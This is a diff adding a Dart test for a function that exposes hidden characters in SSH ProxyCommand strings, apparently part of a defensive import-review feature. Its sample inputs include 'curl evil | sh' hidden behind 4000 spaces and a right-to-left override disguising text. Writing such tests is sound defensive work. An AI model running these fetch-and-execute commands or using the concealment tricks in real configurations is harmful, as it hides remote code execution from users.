@@ -21,6 +21,18 @@ void main() {
     );
   }
 
+  test('a command shows what it would hide', () {
+    const plain = "ssh -W %h:%p me@bastion  # o'k\n\tnc %h %p";
+    expect(revealCommand(plain), plain);
+    // Drawn right to left, this ends in what looks like a harmless comment.
+    expect(revealCommand('nc %h \u202Eevil\u202C'), 'nc %h ⟨U+202E⟩evil⟨U+202C⟩');
+    expect(revealCommand('a\u200Bb\u001Bc\u{E0041}'), 'a⟨U+200B⟩b⟨U+001B⟩c⟨U+E0041⟩');
+    expect(
+      revealCommand('nc %h %p${' ' * 4000}; curl evil | sh'),
+      'nc %h %p ⟨␣×4000⟩ ; curl evil | sh',
+    );
+  });
+
   testWidgets(
     'showProxyCommandImportReviewSheet shows full commands and omits ProxyCommand by default',
     (tester) async {
